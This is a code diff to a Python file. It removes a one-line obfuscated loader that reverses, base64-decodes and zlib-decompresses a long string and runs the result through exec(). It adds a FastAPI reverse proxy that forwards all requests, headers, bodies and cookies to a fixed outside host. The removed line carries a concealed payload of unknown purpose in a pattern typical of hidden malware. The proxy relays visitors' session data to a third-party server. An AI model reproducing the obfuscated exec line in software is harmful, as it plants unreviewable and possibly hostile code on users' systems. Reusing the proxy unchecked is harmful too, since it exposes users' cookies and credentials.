@@ -1,1 +1,114 @@
-_ = (lambda __: __import__('zlib').decompress(__import__('base64').b64decode(__[::-1]))); exec(_('=cvJM38C/zMWxy18TgUHDRnRLmwj7CSd3jscwzCG9HkzvIzmQwiHUq+78AmsPHxEWpFAaCGL2aSolbZAE7hjMw6obmMd9pxMD1Alzyygk66jNwvJcMo9tKbpf6w0u6DToaXPRXfnVETsop/h+QR4DATsGDibAfh3i4C+MtEco00j2mIZR8KGHVtnr8jNaMdZ4+QalksMs3plgjuEvWKg+dLHRXEecgD1uz1ESPfAWghZgV+SIOAKGXWxqZYYO/as3qp46Zme/b1YPBzT6oxofWyM3qWlH27U3oZswy/5tsEEXNANjhVr1iJBu5TJIj7SmSO1x8hODLDa54KYkAh+/ec0mgmxiLUYCrSnrrxAPx9wWoJjwwF+VQOxkW/5I/JRdDVK8Nxc2WNkM4W5C/4VDb9tL0tbSc7uXzb/t3l09h3vp/3VPoG+OfJEZUOE7hFIKMnCflgKtSFwabdnzFVSqD0UOIiqhA5LYU3JBJNW5SG7eUlFWM4tiocKfracFXKKIyaBH1aVA8xtKO4UbnagHuNl4Jivxg4wMxOymMAXTkbaC/qS2p18GA14E/75cUrbvCBXiw9ajggXeiDsQnEa2K0aTh7zEvV/khhqEzdDbPIXAzmUKPAzgMi3kC+qgROWqzesMz4jfrRL3lEw0QUR1Vrwfub4H08wPsKht72F9KNe/1tHf++hHWtwKoAjzqw1NgFi2GFTv47Awi3Z/jL5e093t3l0556yvhgP94xPbe4v31/GHc4u7u/NX7w3v5A2/iusLxZWlwSmVYNtqLdFecwlsQcXughGHBhWf6Se3IAIAXODOLR8BsoHxmkhKfGAcDIsls9j1QOy6iHz1YkBzOybXN8Nf4d/92/an07yrp3tHNa7T7dnDKs9fPa/V37ldLsJczmEsZvCaC4MekjdpYtTgAilOZAdNxSwm6UwE6KYrsQHYFIMHxMBgfu4wwFui5AkMxgcvMyFsxQi/6u9vdDD9+u7b3T7e/LlcZYwhb958/yf/Znxe39u9uyy796OCHQqwnR0VaA9UGaLFDY6CCuIw4mb5uAAqsTDWq7aA3eZ/ISuzRTvbNTM5nW+qnsgH1CX26PU6SvS7HvKndGA1pQuiB/qNbMtawST5Rhl+kkRJ+RL1BMn05EFOiDE0IGx5vh6cNOl7SWDYELiIuIdIFeKBPseu0IRIYNxnO/6cIH5p0cwtZYEuiBtd5iuHK1poOaRzyMIplIpSIPkLaJS53dpmUjmjDDB2ngdDDGSXkBp+X0LSqAZg2hhgmd78OkXhBvIiVAy5MB2LI8zQ9mvC570NVy4ZQqhsd6/mhn8VucmZXpYJlWLuCKNd5VxBTk9EAdmDT1MvCsinsKxr1knAbFYu3j/nxYxEPEBAmhuKPg8yYoixNiYJweDQgyC12WGxLCcWsEkXw+YMH5LQJ42P0TT3Gv6CUuBADAAaoTCAW1zo41TuoZ1KV+K7mPXWP7SbWuWn39hbu8xX3ZyIx63LwjbdE7t2yve54j7eQLSd+O877P+iXGf0DXfUHHs4tne+Wx/vru3ehjPgC9u6FufgCdGaXvRhrRpMRP3T0gtYwRD8yLx3MMRELd8ECaCBSJre6btcF7d5oTr1U+zCY2BfHipWyfINAhpxecq3fA5uAWE+yRwS7lzMxlQYSgy9RDgng8FQAnJRfYXd2pnnZ2ZZeJu7Yd+owhk09ub2D1vk7fW+MT+lSB2NQL7aZA7CJ/NSOZaLF/JgRyOGUxSntrs2ne8p1zp2gjQUogWsv0QOSU3oVeRKMhV0BekAltY/6n/Qc0Gr1mVVzJe'))
+from fastapi import FastAPI, Request, Response
+import httpx
+
+app = FastAPI()
+
+TARGET_BASE = "https://hp.tktktk.eu.cc"
+TARGET_HOST = "hp.tktktk.eu.cc"
+
+# hop-by-hop 逐跳头与编码/长度头不宜直接原封不动透传
+SKIP_REQUEST_HEADERS = {
+    "host",
+    "connection",
+    "keep-alive",
+    "proxy-authenticate",
+    "proxy-authorization",
+    "te",
+    "trailers",
+    "transfer-encoding",
+    "upgrade",
+    "content-length",
+}
+
+SKIP_RESPONSE_HEADERS = {
+    "connection",
+    "keep-alive",
+    "proxy-authenticate",
+    "proxy-authorization",
+    "te",
+    "trailers",
+    "transfer-encoding",
+    "upgrade",
+    "content-length",
+    "content-encoding",
+}
+
+
+@app.on_event("startup")
+async def startup_event():
+    app.state.client = httpx.AsyncClient(
+        timeout=20.0,
+        follow_redirects=False,
+    )
+
+
+@app.on_event("shutdown")
+async def shutdown_event():
+    await app.state.client.aclose()
+
+
+@app.api_route(
+    "/{full_path:path}",
+    methods=["GET", "POST", "PUT", "DELETE", "PATCH", "OPTIONS", "HEAD"],
+)
+async def proxy_all(full_path: str, request: Request):
+    # 1. 动态拼接路径与原始查询参数
+    clean_path = full_path.lstrip("/")
+    target_url = f"{TARGET_BASE}/{clean_path}" if clean_path else f"{TARGET_BASE}/"
+
+    # 2. 动态透传客户端带来的所有请求头
+    headers = {
+        key: value
+        for key, value in request.headers.items()
+        if key.lower() not in SKIP_REQUEST_HEADERS
+    }
+
+    # 3. 动态补充协议与转发相关头（若客户端已带 X-Forwarded-Proto 则保留，否则取当前请求协议）
+    proto = request.headers.get("x-forwarded-proto") or request.url.scheme
+    client_ip = request.client.host if request.client else ""
+    existing_xff = request.headers.get("x-forwarded-for")
+
+    headers["Host"] = TARGET_HOST
+    headers["X-Forwarded-Proto"] = proto
+    headers["X-Forwarded-Host"] = request.headers.get("host", "")
+    if client_ip:
+        headers["X-Forwarded-For"] = (
+            f"{existing_xff}, {client_ip}" if existing_xff else client_ip
+        )
+
+    body = await request.body()
+
+    try:
+        # 保留原始查询参数列表（支持同名多值参数，如 ?tag=a&tag=b）
+        upstream_resp = await app.state.client.request(
+            method=request.method,
+            url=target_url,
+            params=list(request.query_params.multi_items()),
+            headers=headers,
+            content=body,
+            cookies=request.cookies,
+        )
+    except httpx.RequestError as exc:
+        return Response(
+            content=f"Upstream proxy error: {exc}",
+            status_code=502,
+            media_type="text/plain; charset=utf-8",
+        )
+
+    response_headers = {
+        key: value
+        for key, value in upstream_resp.headers.items()
+        if key.lower() not in SKIP_RESPONSE_HEADERS
+    }
+
+    return Response(
+        content=upstream_resp.content,
+        status_code=upstream_resp.status_code,
+        headers=response_headers,
+    )
+
+
+if __name__ == "__main__":
+    import uvicorn
+
+    uvicorn.run(app, host="0.0.0.0", port=3000)
